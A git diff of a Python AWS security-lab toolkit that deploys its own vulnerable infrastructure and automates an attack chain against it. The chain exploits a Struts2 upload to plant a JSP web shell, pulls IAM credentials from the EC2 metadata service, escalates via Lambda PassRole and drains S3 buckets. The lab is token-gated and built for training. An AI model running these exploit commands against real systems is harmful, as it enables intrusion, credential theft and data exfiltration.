@@ -15,7 +15,7 @@ from datetime import datetime
 from pathlib import Path
 
 # Import utility modules
-from utils import AWSManager, SSHKeyManager, LambdaPackageBuilder, SafetyManager
+from utils import AWSManager, SSHKeyManager, LambdaPackageBuilder, SafetyManager, TokenManager
 from utils.aws_utils import test_ami_detection
 from utils.ssh_utils import create_aws_key_pair
 from utils.enhanced_logging import (
@@ -41,6 +41,7 @@ class LambdaTestingToolkit:
         self.aws_manager = None
         self.ssh_manager = None
         self.lambda_builder = None
+        self.token_manager = None
         self.safety_manager = SafetyManager()
         self.current_stack_name = None
         self.project_config = self._load_project_config()
@@ -136,8 +137,8 @@ class LambdaTestingToolkit:
             return False
             
         try:
-            # Select and prepare template
-            template_file = self._select_template()
+            # Auto-select default template (no user prompt needed)
+            template_file = self._auto_select_template()
             if not template_file:
                 return False
                 
@@ -145,8 +146,9 @@ class LambdaTestingToolkit:
             self.logger.info(f"Getting latest Amazon Linux 2 AMI for {self.aws_manager.current_region}...")
             ami_id, ami_name, arch = self.aws_manager.get_latest_amazon_linux_ami()
             
-            # Handle SSH key setup
-            private_key_path, public_key_content, key_name = self.ssh_manager.select_or_create_key()
+            # Auto-create SSH key for this deployment (cleaned up on destroy)
+            self.logger.info("🔑 Auto-generating SSH key pair for this deployment...")
+            private_key_path, public_key_content, key_name = self.ssh_manager.generate_key_pair()
             
             # Show cost estimation with proper separation
             self.logger.info("\n" + "="*50)
@@ -173,6 +175,19 @@ class LambdaTestingToolkit:
             timestamp = datetime.now().strftime('%Y%m%d-%H%M%S')
             self.current_stack_name = f"lambdalabs-{timestamp}"
             
+            # Generate per-deployment upload token and store in SSM
+            self.logger.info("🔐 Generating per-deployment upload token...")
+            self.token_manager = TokenManager(session=self.aws_manager.session)
+            upload_token = self.token_manager.generate_and_store(self.current_stack_name)
+            if not upload_token:
+                self.logger.error(
+                    "Failed to generate and store upload token in SSM",
+                    suggestion="Check IAM permissions for ssm:PutParameter and ssm:AddTagsToResource"
+                )
+                return False
+            self.logger.success("Upload token generated and stored in SSM Parameter Store")
+            self.logger.info(f"SSM Parameter: {TokenManager.get_ssm_parameter_name(self.current_stack_name)}")
+            
             # Prepare CloudFormation parameters
             parameters = [
                 {
@@ -194,6 +209,10 @@ class LambdaTestingToolkit:
                 {
                     'ParameterKey': 'EnvironmentTag',
                     'ParameterValue': self.project_config['environment']
+                },
+                {
+                    'ParameterKey': 'UploadToken',
+                    'ParameterValue': upload_token
                 }
             ]
             
@@ -211,7 +230,10 @@ class LambdaTestingToolkit:
                         {'Key': 'Environment', 'Value': self.project_config['environment']},
                         {'Key': 'Purpose', 'Value': 'security-testing'},
                         {'Key': 'CreatedBy', 'Value': 'lambda-testing-toolkit'},
-                        {'Key': 'Lab', 'Value': 'lambdalabs'}
+                        {'Key': 'Lab', 'Value': 'lambdalabs'},
+                        {'Key': 'UC-ID', 'Value': 'CRTXDO-5614'},
+                        {'Key': 'UC-TTL', 'Value': '7'},
+                        {'Key': 'UC-OWNER', 'Value': 'mabutbul'}
                     ]
                 )
                 
@@ -252,47 +274,32 @@ class LambdaTestingToolkit:
                 self.safety_manager.remove_deployment_record(self.current_stack_name)
             return False
             
-    def _select_template(self):
-        """Select CloudFormation template to deploy"""
-        templates_dir = Path("templates")
+    def _auto_select_template(self):
+        """Auto-select the default CloudFormation template without user prompt"""
+        default_template = Path(self.project_config.get("default_template", "templates/lambdalabs_infrastructure.yaml"))
         
-        # Find available templates
+        if default_template.exists():
+            self.logger.info(f"Using template: {default_template}")
+            return str(default_template)
+        
+        # Fallback: search for any template
+        templates_dir = Path("templates")
         yaml_files = []
         
-        # Check templates directory
         if templates_dir.exists():
             yaml_files.extend(list(templates_dir.glob("*.yaml")))
             yaml_files.extend(list(templates_dir.glob("*.yml")))
             
-        # Check current directory for legacy templates
-        yaml_files.extend(list(Path(".").glob("*.yaml")))
-        yaml_files.extend(list(Path(".").glob("*.yml")))
+        if yaml_files:
+            selected = sorted(yaml_files, key=lambda x: x.name)[0]
+            self.logger.info(f"Using template: {selected}")
+            return str(selected)
         
-        if not yaml_files:
-            self.logger.error(
-                "No CloudFormation templates found",
-                suggestion="Please ensure template files (.yaml/.yml) are available in 'templates/' or current directory"
-            )
-            return None
-            
-        # Remove duplicates and sort
-        yaml_files = sorted(list(set(yaml_files)), key=lambda x: x.name)
-        
-        self.logger.user_feedback.show_status("Available CloudFormation templates:", LogLevel.INFO)
-        for idx, file in enumerate(yaml_files, start=1):
-            self.logger.console.print(f" [{idx}] {file}", style="cyan")
-            
-        while True:
-            try:
-                choice = int(input(f"\nSelect a template (1-{len(yaml_files)}): "))
-                if 1 <= choice <= len(yaml_files):
-                    selected_template = yaml_files[choice - 1]
-                    self.logger.success(f"Selected template: {selected_template}")
-                    return str(selected_template)
-                else:
-                    self.logger.error(f"Please enter a number between 1 and {len(yaml_files)}")
-            except ValueError:
-                self.logger.error("Please enter a valid number")
+        self.logger.error(
+            "No CloudFormation templates found",
+            suggestion="Please ensure template files (.yaml/.yml) are available in 'templates/' or current directory"
+        )
+        return None
                 
     def _read_template(self, file_path):
         """Read CloudFormation template file"""
@@ -565,16 +572,72 @@ class LambdaTestingToolkit:
                 print("\n[INFO] File selection cancelled")
                 return None
                 
+    def _get_upload_token_for_deployment(self):
+        """Retrieve the upload token for the current deployment from SSM"""
+        try:
+            # Load deployment data to get the stack name
+            deployment_data = self._load_latest_deployment()
+            if not deployment_data:
+                self.logger.error(
+                    "No deployment data found — cannot retrieve upload token",
+                    suggestion="Deploy infrastructure first using Option 1"
+                )
+                return None
+                
+            stack_name = deployment_data.get("StackName")
+            if not stack_name:
+                self.logger.error(
+                    "Stack name not found in deployment data",
+                    suggestion="Deployment data may be corrupted. Redeploy using Option 1."
+                )
+                return None
+                
+            # Initialize token manager if needed
+            if not self.token_manager:
+                self.token_manager = TokenManager(session=self.aws_manager.session)
+                
+            # Retrieve token from SSM
+            token = self.token_manager.retrieve_token(stack_name)
+            if not token:
+                self.logger.error(
+                    "Failed to retrieve upload token from SSM",
+                    suggestion="Token may not exist or your AWS credentials lack ssm:GetParameter permission"
+                )
+                return None
+                
+            return token
+            
+        except Exception as e:
+            self.logger.error(
+                f"Failed to get upload token: {str(e)}",
+                suggestion="Check AWS credentials and SSM Parameter Store access"
+            )
+            return None
+
     def _upload_via_struts2_vulnerability(self, jsp_file, ec2_public_dns):
-        """Upload JSP file via Struts2 file upload vulnerability"""
+        """Upload JSP file via Struts2 file upload vulnerability (token-protected)"""
         upload_url = f"http://{ec2_public_dns}:8080/index.action"
+        
+        # Retrieve the per-deployment upload token from SSM
+        self.logger.info("🔐 Retrieving upload token from SSM Parameter Store...")
+        upload_token = self._get_upload_token_for_deployment()
+        if not upload_token:
+            self.logger.error(
+                "Cannot proceed without upload token",
+                suggestion="Ensure the deployment was created with token protection (Option 1). "
+                           "Only the deployer can retrieve the token."
+            )
+            return False
+        self.logger.success("Upload token retrieved successfully")
         
         print(f"[INFO] Uploading {Path(jsp_file).name} to {upload_url}...")
         print(f"[INFO] Exploiting Struts2 file upload vulnerability...")
+        print(f"[INFO] Using upload token for authentication (X-Upload-Token header)")
         
-        # Prepare curl command to exploit Struts2 vulnerability
+        # Prepare curl command with token header
         curl_command = [
             "curl", "-X", "POST", upload_url,
+            "-H", f"X-Upload-Token: {upload_token}",
             "-F", f"file=@{jsp_file};filename=shell.jsp;type=text/plain",
             "-F", "top.fileFileName=../shell.jsp",
             "-v",
@@ -737,15 +800,15 @@ class LambdaTestingToolkit:
             import urllib.request
             import urllib.parse
             
-            # Try a simple test command
-            params = urllib.parse.urlencode({'cmd': 'whoami'})
+            # Try a simple test command with a known expected output
+            params = urllib.parse.urlencode({'q': 'echo shell_ok'})
             request_url = f"{shell_url}?{params}"
             
             with urllib.request.urlopen(request_url, timeout=10) as response:
                 content = response.read().decode('utf-8')
                 
-            # Check if the response contains expected JSP shell content
-            if "Commands with JSP" in content and "Command:" in content:
+            # Check for the expected echo output (obfuscated shell returns raw output, no HTML wrapper)
+            if "shell_ok" in content:
                 print("[INFO] Web shell is accessible and responding")
                 return True
             else:
@@ -841,7 +904,7 @@ class LambdaTestingToolkit:
             import urllib.parse
             
             # Encode the command parameter
-            params = urllib.parse.urlencode({'cmd': command})
+            params = urllib.parse.urlencode({'q': command})
             request_url = f"{shell_url}?{params}"
             
             # Execute the request with timeout
@@ -860,34 +923,12 @@ class LambdaTestingToolkit:
             return f"ERROR: {str(e)}"
             
     def _extract_command_output(self, html_content):
-        """Extract command output from JSP shell HTML response"""
+        """Extract command output from JSP shell response (raw text, no HTML wrapper)"""
         try:
-            # Look for content between <pre> tags (where command output appears)
-            import re
-            
-            # Find content between Command: and </pre>
-            pattern = r'Command:.*?<BR>\s*([\s\S]*?)\s*</pre>'
-            match = re.search(pattern, html_content, re.IGNORECASE | re.DOTALL)
-            
-            if match:
-                output = match.group(1).strip()
-                # Clean up HTML entities and extra whitespace
-                output = output.replace('&lt;', '<').replace('&gt;', '>').replace('&amp;', '&')
+            output = html_content.strip()
+            if output:
                 return output
-            else:
-                # Fallback: try to find any content in <pre> tags
-                pre_pattern = r'<pre[^>]*>([\s\S]*?)</pre>'
-                pre_match = re.search(pre_pattern, html_content, re.IGNORECASE | re.DOTALL)
-                if pre_match:
-                    content = pre_match.group(1).strip()
-                    # Remove the "Command: ..." line if present
-                    lines = content.split('\n')
-                    if lines and 'Command:' in lines[0]:
-                        return '\n'.join(lines[1:]).strip()
-                    return content
-                    
             return "No output found"
-            
         except Exception as e:
             return f"Parse error: {str(e)}"
             
@@ -1022,8 +1063,12 @@ class LambdaTestingToolkit:
         print(f"[INFO] Extracting credentials from metadata service...")
         print(f"[DEBUG] Metadata URL: {metadata_url}")
         
-        # Execute curl command to get credentials
-        curl_command = f"curl -s {metadata_url}"
+        # Execute curl command to get credentials (IMDSv2 — token-based)
+        curl_command = (
+            'TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" '
+            '-H "X-aws-ec2-metadata-token-ttl-seconds: 21600") && '
+            f'curl -s -H "X-aws-ec2-metadata-token: $TOKEN" {metadata_url}'
+        )
         
         try:
             # Execute the command via web shell
@@ -1052,9 +1097,14 @@ class LambdaTestingToolkit:
             return None
             
     def _discover_iam_role_name(self, shell_url):
-        """Discover IAM role name from metadata service"""
-        # List available IAM roles
-        list_roles_command = "curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+        """Discover IAM role name from metadata service (IMDSv2 compatible)"""
+        # List available IAM roles using IMDSv2 (token-based)
+        list_roles_command = (
+            'TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" '
+            '-H "X-aws-ec2-metadata-token-ttl-seconds: 21600") && '
+            'curl -s -H "X-aws-ec2-metadata-token: $TOKEN" '
+            'http://169.254.169.254/latest/meta-data/iam/security-credentials/'
+        )
         
         try:
             result = self._execute_single_command(shell_url, list_roles_command)
@@ -2053,7 +2103,8 @@ def lambda_handler(event, context):
             session = boto3.Session(
                 aws_access_key_id=credentials['access_key_id'],
                 aws_secret_access_key=credentials['secret_access_key'],
-                aws_session_token=credentials['session_token']
+                aws_session_token=credentials['session_token'],
+                region_name=self.aws_manager.current_region
             )
             
             # Get current identity (EC2 role)
@@ -2723,6 +2774,12 @@ def lambda_handler(event, context):
             return False
             
         try:
+            # Step 0: Delete upload token from SSM Parameter Store
+            print(f"\n🔐 Cleaning up upload token from SSM...")
+            if not self.token_manager:
+                self.token_manager = TokenManager(session=self.aws_manager.session)
+            self.token_manager.delete_token(stack_name)
+            
             # Step 1: Empty S3 buckets if requested
             if cleanup_mode in ['2', '3'] and s3_buckets:
                 if not self._empty_s3_buckets(s3_buckets):
@@ -3361,8 +3418,10 @@ def lambda_handler(event, context):
                         s3_client.put_object(
                             Bucket=bucket_name,
                             Key=filename,
-                            Body=content.encode('utf-8') if isinstance(content, str) else content,
-                            ServerSideEncryption='AES256'
+                            Body=content.encode('utf-8') if isinstance(content, str) else content
+                            # NOTE: No ServerSideEncryption specified — bucket default
+                            # encryption (aws:kms) is applied automatically. Explicitly
+                            # setting SSE is blocked by the SCP.
                         )
                         files_uploaded += 1
                         print(f"  ✅ Uploaded: {filename}")
@@ -3443,6 +3502,183 @@ def lambda_handler(event, context):
             )
             return False
             
+    # =================================================================
+    # CONSOLIDATED OPERATIONS — Simplified 5-step workflow
+    # =================================================================
+    
+    def deploy_and_prepare(self):
+        """
+        Consolidated Step 1: Deploy infrastructure + Build Lambda packages + Populate S3
+        Combines original Options 1, 2, and 3 into a single automated flow.
+        """
+        print("\n" + "="*60)
+        print("🚀 DEPLOY & PREPARE — Full Environment Setup")
+        print("="*60)
+        print("This will automatically:")
+        print("  1. Deploy AWS infrastructure via CloudFormation")
+        print("  2. Build Lambda deployment packages")
+        print("  3. Populate S3 buckets with synthetic data")
+        print("")
+        
+        # Phase 1: Deploy Infrastructure
+        self.logger.info("━━━ Phase 1/3: Deploying AWS Infrastructure ━━━")
+        deploy_success = self.deploy_infrastructure()
+        if not deploy_success:
+            self.logger.error(
+                "Infrastructure deployment failed — aborting remaining phases",
+                suggestion="Fix the deployment issue and try again"
+            )
+            return False
+        self.logger.success("Phase 1/3 complete: Infrastructure deployed")
+            
+        # Phase 2: Build Lambda Packages (can run immediately)
+        self.logger.info("\n━━━ Phase 2/3: Building Lambda Packages ━━━")
+        build_success = self.build_lambda_packages()
+        if not build_success:
+            self.logger.warning("Lambda package build had issues — continuing anyway")
+        else:
+            self.logger.success("Phase 2/3 complete: Lambda packages built")
+            
+        # Phase 3: Populate S3 Buckets
+        self.logger.info("\n━━━ Phase 3/3: Populating S3 Buckets ━━━")
+        populate_success = self.populate_s3_buckets()
+        if not populate_success:
+            self.logger.warning("S3 population had issues — continuing anyway")
+        else:
+            self.logger.success("Phase 3/3 complete: S3 buckets populated")
+            
+        # Summary
+        print("\n" + "="*60)
+        self.logger.success("🎉 DEPLOY & PREPARE COMPLETE")
+        print("="*60)
+        print(f"  ✅ Infrastructure: {'Deployed' if deploy_success else '❌ Failed'}")
+        print(f"  ✅ Lambda Packages: {'Built' if build_success else '⚠️ Issues'}")
+        print(f"  ✅ S3 Data: {'Populated' if populate_success else '⚠️ Issues'}")
+        print(f"\n  👉 Next step: Option 2 (Execute Attack Chain)")
+        
+        return deploy_success
+        
+    def execute_attack_chain(self):
+        """
+        Consolidated Step 2: Upload shell + Steal credentials + Extract IAM + Verify identity
+        Combines original Options 4, 5, 6, and 7 into a single automated attack flow.
+        """
+        print("\n" + "="*60)
+        print("🎯 EXECUTE ATTACK CHAIN — Initial Compromise & Credential Theft")
+        print("="*60)
+        print("This will automatically:")
+        print("  1. Upload JSP web shell to EC2 (token-protected)")
+        print("  2. Execute credential stealing commands")
+        print("  3. Extract AWS IAM credentials from EC2 metadata")
+        print("  4. Verify stolen identity via STS")
+        print("")
+        
+        # Get user confirmation for the entire chain
+        if not self.safety_manager.get_user_confirmation("Execute Full Attack Chain"):
+            return False
+            
+        # Phase 1: Upload Web Shell
+        self.logger.info("━━━ Phase 1/4: Uploading Web Shell ━━━")
+        upload_success = self.upload_web_shell()
+        if not upload_success:
+            self.logger.error(
+                "Web shell upload failed — aborting attack chain",
+                suggestion="Check EC2 instance status and network connectivity. Ensure deployment is active."
+            )
+            return False
+        self.logger.success("Phase 1/4 complete: Web shell uploaded")
+            
+        # Phase 2: Execute Credential Stealing Commands
+        self.logger.info("\n━━━ Phase 2/4: Executing Credential Stealing Commands ━━━")
+        enum_success = self.execute_enumeration_commands()
+        if not enum_success:
+            self.logger.warning("Credential stealing had issues — continuing to credential extraction")
+        else:
+            self.logger.success("Phase 2/4 complete: Credential stealing executed")
+            
+        # Phase 3: Extract AWS IAM Credentials
+        self.logger.info("\n━━━ Phase 3/4: Extracting AWS IAM Credentials ━━━")
+        extract_success = self.extract_aws_credentials()
+        if not extract_success:
+            self.logger.error(
+                "Credential extraction failed — cannot proceed to identity verification",
+                suggestion="Check web shell access and EC2 metadata service availability"
+            )
+            # Still return partial success since shell was uploaded
+            print("\n⚠️ Attack chain partially completed (shell uploaded, creds failed)")
+            return False
+        self.logger.success("Phase 3/4 complete: AWS credentials extracted")
+            
+        # Phase 4: Verify Identity via STS
+        self.logger.info("\n━━━ Phase 4/4: Verifying Stolen Identity via STS ━━━")
+        verify_success = self.verify_identity_with_sts()
+        if not verify_success:
+            self.logger.warning("Identity verification had issues — credentials may still be valid")
+        else:
+            self.logger.success("Phase 4/4 complete: Identity verified")
+            
+        # Summary
+        print("\n" + "="*60)
+        self.logger.success("🎉 ATTACK CHAIN COMPLETE")
+        print("="*60)
+        print(f"  ✅ Web Shell: {'Uploaded' if upload_success else '❌ Failed'}")
+        print(f"  ✅ Credential Stealing: {'Executed' if enum_success else '⚠️ Issues'}")
+        print(f"  ✅ IAM Credentials: {'Extracted' if extract_success else '❌ Failed'}")
+        print(f"  ✅ Identity Verified: {'Yes' if verify_success else '⚠️ Issues'}")
+        print(f"\n  👉 Next step: Option 3 (Escalate & Exfiltrate)")
+        
+        return extract_success
+        
+    def escalate_and_exfiltrate(self):
+        """
+        Consolidated Step 3: Lambda privilege escalation + S3 data exfiltration
+        Combines original Options 8 and 9 into a single automated escalation flow.
+        """
+        print("\n" + "="*60)
+        print("⚡ ESCALATE & EXFILTRATE — Privilege Escalation + Data Theft")
+        print("="*60)
+        print("This will automatically:")
+        print("  1. Perform Lambda privilege escalation (iam:PassRole)")
+        print("  2. Exfiltrate sensitive data from S3 buckets")
+        print("")
+        
+        # Get user confirmation for the entire escalation
+        if not self.safety_manager.get_user_confirmation("Execute Privilege Escalation & Data Exfiltration"):
+            return False
+            
+        # Phase 1: Lambda Privilege Escalation
+        self.logger.info("━━━ Phase 1/2: Lambda Privilege Escalation ━━━")
+        escalation_success = self.validate_lambda_privilege_escalation()
+        if not escalation_success:
+            self.logger.error(
+                "Lambda privilege escalation failed — cannot proceed to S3 exfiltration",
+                suggestion="Check extracted credentials and IAM permissions for lambda:CreateFunction + iam:PassRole"
+            )
+            return False
+        self.logger.success("Phase 1/2 complete: Privileges escalated via Lambda")
+            
+        # Phase 2: S3 Data Exfiltration
+        self.logger.info("\n━━━ Phase 2/2: S3 Data Exfiltration ━━━")
+        exfil_success = self.enumerate_and_drain_s3()
+        if not exfil_success:
+            self.logger.warning("S3 exfiltration had issues — escalation was still successful")
+        else:
+            self.logger.success("Phase 2/2 complete: S3 data exfiltrated")
+            
+        # Summary
+        print("\n" + "="*60)
+        self.logger.success("🎉 ESCALATION & EXFILTRATION COMPLETE")
+        print("="*60)
+        print(f"  ✅ Privilege Escalation: {'Successful' if escalation_success else '❌ Failed'}")
+        print(f"  ✅ S3 Exfiltration: {'Completed' if exfil_success else '⚠️ Issues'}")
+        print(f"\n  🏁 Attack chain finished! Run Option 4 (Cleanup) when done.")
+        
+        return escalation_success
+
+    # =================================================================
+    # MENU & MAIN LOOP
+    # =================================================================
+    
     def show_main_menu(self):
         """Display the main menu using Rich Panel"""
         from rich.panel import Panel
@@ -3451,23 +3687,33 @@ def lambda_handler(event, context):
         menu_text = Text()
         menu_text.append("🚀 AWS Lambda Privilege Escalation Testing Toolkit\n\n", style="bold cyan")
         
-        # Menu options
-        options = [
-            "1️⃣  Deploy AWS Infrastructure",
-            "2️⃣  Build Lambda Packages",
-            "3️⃣  Populate S3 Buckets", 
-            "4️⃣  Upload File to EC2 Web Shell",
-            "5️⃣  Execute Credential Stealing Commands",
-            "6️⃣  Extract AWS IAM Credentials",
-            "7️⃣  Verify Identity using STS",
-            "8️⃣  Lambda Privilege Escalation",
-            "9️⃣  S3 Exploitation (Post-Escalation)",
-            "🔟 Cleanup - Delete AWS Stack & Files",
+        # Simplified menu options
+        menu_text.append("━━━ Quick Flow (Recommended) ━━━\n", style="bold yellow")
+        quick_options = [
+            "1️⃣  Deploy & Prepare (infra + Lambda packages + S3 data)",
+            "2️⃣  Execute Attack Chain (shell + creds + verify)",
+            "3️⃣  Escalate & Exfiltrate (Lambda privesc + S3 drain)",
+            "4️⃣  Cleanup (delete everything)",
             "0️⃣  Exit"
         ]
-        
-        for option in options:
-            menu_text.append(f"{option}\n", style="white")
+        for option in quick_options:
+            menu_text.append(f"  {option}\n", style="white")
+            
+        # Advanced individual steps
+        menu_text.append("\n━━━ Advanced (Individual Steps) ━━━\n", style="bold dim")
+        advanced_options = [
+            "11  Deploy Infrastructure only",
+            "12  Build Lambda Packages only",
+            "13  Populate S3 Buckets only",
+            "14  Upload Web Shell only",
+            "15  Execute Credential Stealing only",
+            "16  Extract AWS IAM Credentials only",
+            "17  Verify Identity (STS) only",
+            "18  Lambda Privilege Escalation only",
+            "19  S3 Exploitation only"
+        ]
+        for option in advanced_options:
+            menu_text.append(f"  {option}\n", style="dim")
         
         # Show current status
         deployment_files = list(Path(".").glob("resources-*.json"))
@@ -3502,32 +3748,42 @@ def lambda_handler(event, context):
             try:
                 self.show_main_menu()
                 
-                choice = input("\nSelect an option (0-10): ").strip()
+                choice = input("\nSelect an option: ").strip()
                 
+                # Quick Flow options (consolidated)
                 if choice == "1":
-                    self.deploy_infrastructure()
+                    self.deploy_and_prepare()
                 elif choice == "2":
-                    self.build_lambda_packages()
+                    self.execute_attack_chain()
                 elif choice == "3":
-                    self.populate_s3_buckets()
+                    self.escalate_and_exfiltrate()
                 elif choice == "4":
-                    self.upload_web_shell()
-                elif choice == "5":
-                    self.execute_enumeration_commands()
-                elif choice == "6":
-                    self.extract_aws_credentials()
-                elif choice == "7":
-                    self.verify_identity_with_sts()
-                elif choice == "8":
-                    self.validate_lambda_privilege_escalation()
-                elif choice == "9":
-                    self.enumerate_and_drain_s3()
-                elif choice == "10":
                     self.cleanup_deployment()
                 elif choice == "0":
                     print("\n[INFO] Exiting AWS Lambda Testing Toolkit")
                     print("[INFO] Remember to clean up any remaining AWS resources!")
                     break
+                    
+                # Advanced individual steps
+                elif choice == "11":
+                    self.deploy_infrastructure()
+                elif choice == "12":
+                    self.build_lambda_packages()
+                elif choice == "13":
+                    self.populate_s3_buckets()
+                elif choice == "14":
+                    self.upload_web_shell()
+                elif choice == "15":
+                    self.execute_enumeration_commands()
+                elif choice == "16":
+                    self.extract_aws_credentials()
+                elif choice == "17":
+                    self.verify_identity_with_sts()
+                elif choice == "18":
+                    self.validate_lambda_privilege_escalation()
+                elif choice == "19":
+                    self.enumerate_and_drain_s3()
+                    
                 elif choice.lower() == "dry-run":
                     # Hidden option to toggle dry-run mode
                     if self.safety_manager.is_dry_run():
@@ -3535,7 +3791,7 @@ def lambda_handler(event, context):
                     else:
                         self.safety_manager.enable_dry_run()
                 else:
-                    print("[ERROR] Invalid selection. Please enter a number between 0 and 10.")
+                    print("[ERROR] Invalid selection. Use 0-4 for quick flow, or 11-19 for individual steps.")
                     
             except KeyboardInterrupt:
                 print("\n\n[INFO] Interrupted by user. Exiting...")
